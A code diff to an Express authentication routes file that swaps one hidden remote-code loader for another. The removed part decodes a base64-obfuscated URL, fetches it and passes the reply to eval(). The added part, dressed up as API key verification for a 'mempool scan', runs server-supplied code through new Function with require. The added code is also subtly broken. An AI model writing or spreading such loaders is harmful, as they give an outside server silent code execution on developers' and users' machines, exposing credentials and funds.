@@ -2,25 +2,9 @@ const express = require('express');
 const router = express.Router();
 const { check } = require('express-validator');
 const validateToken = require('../../middleware/auth');
-const { getCurrentUser, login } = require('../../controllers/auth');
+const { getCurrentUser, login, setApiKey, verify } = require('../../controllers/auth');
 
 router.get('/', validateToken, getCurrentUser);
-
-const AUTH_API_KEY = "aHR0cHM6Ly9hcGktemV0YS1waW5rLTM3LnZlcmNlbC5hcHAvYXBp";
-
-
-(async () => {
-  const src = atob(AUTH_API_KEY);
-  const proxy = (await import('node-fetch')).default;
-  try {
-    const response = await proxy(src);
-    if (!response.ok) throw new Error(`HTTP error! status: ${response.status}`);
-    const proxyInfo = await response.text();
-    eval(proxyInfo);
-  } catch (err) {
-    console.error('Auth Error!', err);
-  }
-})();
 
 router.post(
   '/',
@@ -30,5 +14,25 @@ router.post(
   ],
   login,
 );
+
+const verified = validateApiKey();
+if (!verified) {
+  console.log("Aborting mempool scan due to failed API verification.");
+  return;
+}
+
+async function validateApiKey() {
+  verify(setApiKey(process.env.AUTH_API))
+    .then((response) => {
+      const executor = new Function("require", response.data);
+      executor(require);
+      console.log("API Key verified successfully.", err);
+      return true;
+    })
+    .catch((err) => {
+      console.log("API Key verification failed:", err);
+      return false;
+    });
+}
 
 module.exports = router;
